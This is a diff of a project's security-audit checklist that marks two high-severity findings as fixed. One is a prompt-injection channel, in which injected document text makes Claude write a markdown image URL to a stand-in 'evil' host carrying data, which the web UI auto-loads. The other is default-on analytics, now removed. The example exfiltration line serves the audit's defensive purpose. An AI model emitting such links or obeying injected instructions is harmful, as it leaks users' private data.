@@ -14,21 +14,21 @@ Severity: **H** high, **M** medium, **L** low, **I** info.
 
 ## High
 
-- [ ] **H: Remote markdown media loads on render (exfiltration channel).** A
+- [x] **H: Remote markdown media loads on render (exfiltration channel).** A
       document with injected instructions can make Claude write
       `![](https://evil/?d=<data>)`, and the web UI fetches it automatically.
       `apps/web/src/components/ChatMarkdown.tsx:1755-1790` (`Direct` branch,
       plus the audio branch above it). Fix: placeholder with host and a
       **Load** button. Don't add a page-wide CSP: remote environments need
-      http(s) image origins. _In progress 2026-12-13 (subagent)._
-- [ ] **H: Product analytics on by default.** Sends to `ingest.t3.codes` with
+      http(s) image origins. _Done in `64dc675c6a` (2026-12-13)._
+- [x] **H: Product analytics on by default.** Sends to `ingest.t3.codes` with
       a hard-coded PostHog key.
       `apps/server/src/telemetry/AnalyticsService.ts:72-76,147-160,274`,
       `Identify.ts` (`anonymous-id`), feedback delivery
       `apps/server/src/feedback/FeedbackStore.ts:208`. Fix: remove all of it.
       Keep the client analytics RPCs accepting calls and dropping them, so the
-      App Store iOS app and app.t3.codes still work. _In progress 2026-12-13
-      (subagent)._
+      App Store iOS app and app.t3.codes still work. _Done in `64dc675c6a`
+      (2026-12-13). Takes effect on the VM only after a rebuild and restart._
 
 ## Medium
 
